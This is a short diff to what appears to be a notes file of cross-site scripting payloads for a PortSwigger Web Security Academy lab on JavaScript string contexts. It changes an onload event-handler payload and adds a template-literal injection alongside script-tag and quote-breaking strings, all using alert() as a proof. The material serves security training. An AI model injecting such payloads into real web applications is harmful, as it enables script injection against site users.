@@ -8,8 +8,10 @@ https://portswigger.net/web-security/cross-site-scripting/contexts/lab-javascrip
 
 "><script>alert(22)</script>//
 
-" onload=alert(3)
+"onload=alert(3)>
 
 ';alert(22);//
 
 <script>alert(22)</script>
+
+'${alert(22)}
